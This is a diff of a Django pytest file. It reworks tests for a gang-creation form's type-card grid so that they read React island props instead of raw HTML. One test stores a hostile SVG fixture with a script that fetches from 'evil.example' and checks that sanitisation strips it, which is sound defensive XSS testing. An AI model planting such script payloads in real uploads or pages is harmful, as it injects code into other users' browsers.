@@ -1,9 +1,7 @@
-"""Founding a gang: picking its type, and seeing what that type looks like.
+"""Gang founding type cards retain the selected type and optional artwork.
 
-The type is chosen from a grid of cards rather than a dropdown, so what these
-pin is that the grid is still a plain form control — one radio per type over a
-shared name, submitting the type the reader clicked — and that a type's badge
-is drawn where it has one and nowhere where it does not.
+The create page posts the selected type ID. The island receives the same
+choices the form will accept.
 """
 
 import pytest
@@ -13,6 +11,7 @@ from django.urls import reverse
 
 from n26.core.models import Gang
 from n26.library.models import GangType
+from n26.tests.test_react_helpers import island_props
 
 pytestmark = pytest.mark.django_db
 
@@ -30,16 +29,29 @@ ICON = (
 _FLAIR_WRAPPER = 'class="ml-[0.25em] n26-icon-inline'
 
 
-def _is_checked(body, pk):
-    """Whether the radio carrying ``pk`` came back ticked.
+def _types(response):
+    """Gang-type cards embedded for the create-gang island."""
+    return island_props(response, "create-gang")["gangTypes"]
 
-    Reads the one input's own attributes rather than looking for the word
-    anywhere on the page — the colour picker is a radio group too, and it
-    always has one option ticked.
-    """
-    marker = f'value="{pk}"'
-    start = body.index(marker)
-    return "checked" in body[start : body.index(">", start)]
+
+def _checked(response, pk):
+    """Whether the card for ``pk`` is the one the form will submit."""
+    return next(
+        card["checked"] for card in _types(response) if card["value"] == str(pk)
+    )
+
+
+def _paths(node):
+    """Path data in an allowlisted artwork tree."""
+    if not isinstance(node, dict):
+        return []
+    found = []
+    drawn = node.get("props", {}).get("d")
+    if drawn:
+        found.append(drawn)
+    for child in node.get("children") or []:
+        found.extend(_paths(child))
+    return found
 
 
 @pytest.fixture
@@ -76,15 +88,38 @@ def undrawn(db):
 class TestPickingATypeFromTheGrid:
     """One radio per type, sharing a name, submitting with the form."""
 
+    def test_the_island_carries_the_form_the_page_posts(self, client, tester, drawn):
+        client.force_login(tester)
+        props = island_props(client.get(reverse("n26-create-gang")), "create-gang")
+
+        assert props["action"] == reverse("n26-create-gang")
+        assert props["submitLabel"] == "Create gang"
+        assert props["csrfToken"]
+        assert props["name"] == {
+            "label": "Gang name",
+            "description": "You can change this later.",
+            "errors": [],
+            "value": "",
+        }
+        assert props["startingCredits"]["value"] == ""
+        assert (
+            props["startingCredits"]["description"]
+            == "Leave blank to spend as much as you like."
+        )
+        assert props["colour"]["description"] == (
+            "Shown next to the gang's name wherever it is listed."
+        )
+        assert props["gangType"]["label"] == "Gang type"
+        assert props["gangType"]["errors"] == []
+
     def test_every_type_is_a_radio_on_the_page(self, client, tester, drawn, undrawn):
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
+        response = client.get(reverse("n26-create-gang"))
+        offered = {card["value"] for card in _types(response)}
 
-        assert body.count('type="radio"') >= 2
-        assert f'value="{drawn.pk}"' in body
-        assert f'value="{undrawn.pk}"' in body
-        # One group, so the browser enforces the single choice.
-        assert body.count('name="gang_type"') >= 2
+        assert str(drawn.pk) in offered
+        assert str(undrawn.pk) in offered
+        assert '<select id="gang-type"' not in response.content.decode()
 
     def test_no_dropdown_is_left_behind(self, client, tester, drawn):
         """The select the grid replaced would still submit if it were
@@ -145,6 +180,9 @@ class TestPickingATypeFromTheGrid:
 
         assert response.status_code == 200
         assert "colour" in response.context["form"].errors
+        props = island_props(response, "create-gang")
+        assert props["colour"]["errors"] == ["Choose one of the colours shown."]
+        assert props["name"]["value"] == "Poisoned Paint"
         assert not Gang.objects.filter(name="Poisoned Paint").exists()
 
     def test_a_failed_submit_comes_back_with_the_pick_still_made(
@@ -153,7 +191,7 @@ class TestPickingATypeFromTheGrid:
         """The name is required; getting it wrong must not also cost the
         reader the choice they had already made."""
         client.force_login(tester)
-        body = client.post(
+        response = client.post(
             reverse("n26-create-gang"),
             {
                 "name": "",
@@ -161,10 +199,10 @@ class TestPickingATypeFromTheGrid:
                 "starting_credits": "",
                 "colour": "",
             },
-        ).content.decode()
+        )
 
-        assert _is_checked(body, drawn.pk)
-        assert not _is_checked(body, undrawn.pk)
+        assert _checked(response, drawn.pk)
+        assert not _checked(response, undrawn.pk)
 
     def test_the_budget_a_type_founds_with_is_on_its_card(
         self, client, tester, drawn, undrawn
@@ -172,9 +210,12 @@ class TestPickingATypeFromTheGrid:
         """And a type that states no budget says nothing, rather than
         claiming a number it does not have."""
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
-        assert "Founding budget 1,000¢" in body
-        assert body.count("Founding budget") == 1
+        cards = {
+            card["value"]: card
+            for card in _types(client.get(reverse("n26-create-gang")))
+        }
+        assert cards[str(drawn.pk)]["description"] == "Founding budget 1,000¢"
+        assert cards[str(undrawn.pk)]["description"] == ""
 
 
 class TestATypeAnAuthorHasTurnedOff:
@@ -197,11 +238,12 @@ class TestATypeAnAuthorHasTurnedOff:
 
     def test_it_is_not_one_of_the_cards(self, client, tester, undrawn, shut):
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
+        response = client.get(reverse("n26-create-gang"))
+        offered = {card["value"] for card in _types(response)}
 
-        assert f'value="{undrawn.pk}"' in body
-        assert f'value="{shut.pk}"' not in body
-        assert "Brutes" not in body
+        assert str(undrawn.pk) in offered
+        assert str(shut.pk) not in offered
+        assert "Brutes" not in response.content.decode()
 
     def test_an_archived_type_is_not_offered_either(self, client, tester, undrawn):
         """Archiving is an author's soft delete: it takes nothing back from
@@ -211,9 +253,10 @@ class TestATypeAnAuthorHasTurnedOff:
         gone = GangType.objects.create(name="Corpse Grinder Cults")
         gone.archive()
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
-        assert f'value="{undrawn.pk}"' in body
-        assert "Corpse Grinder Cults" not in body
+        response = client.get(reverse("n26-create-gang"))
+        offered = {card["value"] for card in _types(response)}
+        assert str(undrawn.pk) in offered
+        assert "Corpse Grinder Cults" not in response.content.decode()
 
         response = client.post(
             reverse("n26-create-gang"),
@@ -276,24 +319,32 @@ class TestATypeAnAuthorHasTurnedOff:
 class TestTheBadgeOnTheGrid:
     def test_a_type_with_artwork_draws_it(self, client, tester, drawn):
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
-        assert 'd="M2 2h8v8H2Z"' in body
+        card = next(
+            card
+            for card in _types(client.get(reverse("n26-create-gang")))
+            if card["value"] == str(drawn.pk)
+        )
+        assert _paths(card["icon"]) == ["M2 2h8v8H2Z"]
 
     def test_a_type_without_artwork_holds_no_space(
         self, client, tester, drawn, undrawn
     ):
-        """flair-link draws the badge's wrapper only when there is a badge,
-        so a grid of mixed types keeps one left edge down its names."""
+        """A type with no artwork gets no icon, so its name keeps the same
+        left edge as the names that do have a mark."""
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
-        assert body.count(_FLAIR_WRAPPER) == 1
+        cards = {
+            card["value"]: card
+            for card in _types(client.get(reverse("n26-create-gang")))
+        }
+        assert cards[str(drawn.pk)]["icon"] is not None
+        assert cards[str(undrawn.pk)]["icon"] is None
 
     def test_hostile_artwork_never_reaches_the_page(
         self, client, tester, store_artwork
     ):
         """Artwork is a file an author uploaded and storage handed back.
         It is cleaned where it is drawn, so a page cannot forget to."""
-        GangType.objects.create(
+        trouble = GangType.objects.create(
             name="Trouble",
             icon_url=store_artwork(
                 '<svg viewBox="0 0 8 8"><script>fetch("//evil.example")</script>'
@@ -302,13 +353,17 @@ class TestTheBadgeOnTheGrid:
             ),
         )
         client.force_login(tester)
-        body = client.get(reverse("n26-create-gang")).content.decode()
+        response = client.get(reverse("n26-create-gang"))
+        body = response.content.decode()
 
         assert "evil.example" not in body
         assert "steal()" not in body
         assert "onclick" not in body
         # The drawing itself still arrives — cleaning is not refusing.
-        assert 'd="M0 0"' in body
+        card = next(
+            card for card in _types(response) if card["value"] == str(trouble.pk)
+        )
+        assert _paths(card["icon"]) == ["M0 0"]
 
 
 class TestTheBadgeEverywhereElse:
